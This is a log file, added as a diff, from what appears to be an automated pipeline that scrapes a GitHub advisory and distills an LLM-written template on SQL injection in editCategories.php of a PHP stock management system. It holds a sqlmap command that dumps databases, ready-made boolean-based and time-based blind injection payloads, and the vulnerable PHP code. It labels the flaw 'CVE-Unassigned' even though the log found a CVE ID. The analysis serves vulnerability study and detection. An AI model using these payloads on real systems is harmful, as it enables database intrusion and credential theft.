@@ -1,0 +1,73 @@
+2026-08-09 19:37:44,236 - INFO     - Detected GitHub Security Advisory URL: https://github.com/advisories/GHSA-crg8-w24w-qvmq
+2026-08-09 19:37:44,236 - INFO     - Advisory ID: GHSA-crg8-w24w-qvmq
+2026-08-09 19:37:44,237 - INFO     - Fetching via web scraping...
+2026-08-09 19:37:45,591 - INFO     - Found CVE ID(s): CVE-2024-36779
+2026-08-09 19:37:45,593 - INFO     - Successfully extracted content from GitHub Security Advisory via web scraping
+2026-08-09 19:37:46,382 - INFO     - Detected GitHub Issue URL: https://github.com/CveSecLook/cve/issues/42
+2026-08-09 19:37:46,382 - INFO     - Repository: CveSecLook/cve, Issue: #42
+2026-08-09 19:38:01,479 - INFO     -   Found 6 image(s) in issue
+2026-08-09 19:38:01,480 - INFO     -   Processing image 1/6 with Gemini Vision: 1
+2026-08-09 19:38:03,531 - INFO     -     ✓ Gemini Vision extracted 749 chars
+2026-08-09 19:38:03,531 - INFO     -   Processing image 2/6 with Gemini Vision: 2
+2026-08-09 19:38:05,172 - INFO     -     ✓ Gemini Vision extracted 379 chars
+2026-08-09 19:38:05,173 - INFO     -   Processing image 3/6 with Gemini Vision: 3
+2026-08-09 19:38:07,170 - INFO     -     ✓ Gemini Vision extracted 1006 chars
+2026-08-09 19:38:07,170 - INFO     -   Processing image 4/6 with Gemini Vision: 4
+2026-08-09 19:38:11,896 - INFO     -     ✓ Gemini Vision extracted 3656 chars
+2026-08-09 19:38:11,897 - INFO     -   Processing image 5/6 with Gemini Vision: 5
+2026-08-09 19:38:14,233 - INFO     -     ✓ Gemini Vision extracted 1266 chars
+2026-08-09 19:38:14,233 - INFO     -   Processing image 6/6 with Gemini Vision: 6
+2026-08-09 19:38:15,862 - INFO     -     ✓ Gemini Vision extracted 526 chars
+2026-08-09 19:38:15,862 - INFO     - Successfully extracted content from GitHub Issue
+2026-08-09 19:38:17,052 - INFO     - Requesting LLM to distill thought-template...
+2026-08-09 19:38:20,694 - INFO     - Distilled thought-template:
+### Vulnerability Class: SQL Injection in Stock Management System in PHP 1.0 (CVE-Unassigned, CWE-89)
+
+**Core Principle / Root Cause**: The vulnerability arises from improper neutralization of user-supplied input. Specifically, values retrieved from HTTP POST parameters (`$_POST['editCategoriesName']`, `$_POST['editCategoriesStatus']`, and `$_POST['editCategoriesId']`) are directly concatenated into a dynamic SQL update query without sanitization, validation, or parameterization, allowing an attacker to manipulate the query structure and execute arbitrary SQL commands.
+
+**Attack Pattern / Methodology**:
+- **HTTP Endpoint**: The vulnerable script is `editCategories.php`, which accepts POST requests containing category update parameters.
+- **Vulnerable Parameter**: The primary injection point resides within the `editCategoriesName` parameter, though `editCategoriesStatus` and `editCategoriesId` are similarly handled unsafely.
+- **Payload Structure**: Because the input is injected inside string quotes within a `WHERE` or assignment clause, blind SQL injection techniques—such as boolean-based subqueries and time-based sleep delays (`SLEEP()`)—are effective for extracting data and inferring database states.
+- **Exploitation Steps**:
+  1. An unauthenticated attacker sends a modified HTTP POST request to `editCategories.php` containing SQL payloads injected into the `editCategoriesName` field.
+  2. The application executes the concatenated SQL query against the MySQL database.
+  3. Automated tools like `sqlmap` leverage boolean/time-based inference to map out database schemas, enumerate tables, and extract sensitive information (such as administrative credentials and database contents).
+
+**Detection / Verification Strategy**:
+- **Verification via PoC**: Automated injection testing can be performed using tools like `sqlmap` targeting the POST endpoint:
+  ```bash
+  python sqlmap.py -u "http://localhost/stock/php_action/editCategories.php" --data="editCategoriesName=1&editCategoriesStatus=1&editCategoriesId=7" --method=POST --dbms=mysql --level=5 --risk=3 --batch --dbs --dump
+  ```
+- **Manual Verification Payloads**:
+  - *Boolean-based Blind*: 
+    ```http
+    editCategoriesName=1' AND 2603=(SELECT (CASE WHEN (2603=2603) THEN 2603 ELSE (SELECT 4614 UNION SELECT 5853) END))-- -&editCategoriesStatus=1&editCategoriesId=7
+    ```
+  - *Time-based Blind*: 
+    ```http
+    editCategoriesName=1' AND (SELECT 9162 FROM (SELECT(SLEEP(5)))eYsz)-- sSlF&editCategoriesStatus=1&editCategoriesId=7
+    ```
+
+**Concrete Example Analysis**:
+- **Vulnerable Code Snippet**:
+  ```php
+  <?php 	
+  require_once 'core.php';
+  $valid['success'] = array('success' => false, 'messages' => array());
+  if($_POST) {	
+      $brandName = $_POST['editCategoriesName'];
+      $brandStatus = $_POST['editCategoriesStatus']; 
+      $categoriesId = $_POST['editCategoriesId'];
+
+      // Unsafe concatenation of user input directly into the SQL statement
+      $sql = "UPDATE categories SET categories_name = '$brandName', categories_active = '$brandStatus' WHERE categories_id = '$categoriesId'";
+
+      if($connect->query($sql) === TRUE) {
+          $valid['success'] = true;
+          // ...
+      }
+  }
+  ```
+- **Analysis of Failure**: The variables `$brandName`, `$brandStatus`, and `$categoriesId` are interpolated directly into the SQL string. If an attacker inputs a single quote (`'`), it breaks out of the intended string literal context, allowing arbitrary SQL commands to be appended and executed by the MySQL backend.
+- **Exploitation Outcome**: Execution of the exploit methodology successfully confirmed blind SQL injection points, enumerated 23 databases, and extracted sensitive data including table structures (`brands`, `product`, `order_item`) and administrative user credentials (successfully recovering the hash/password for the `admin` user).
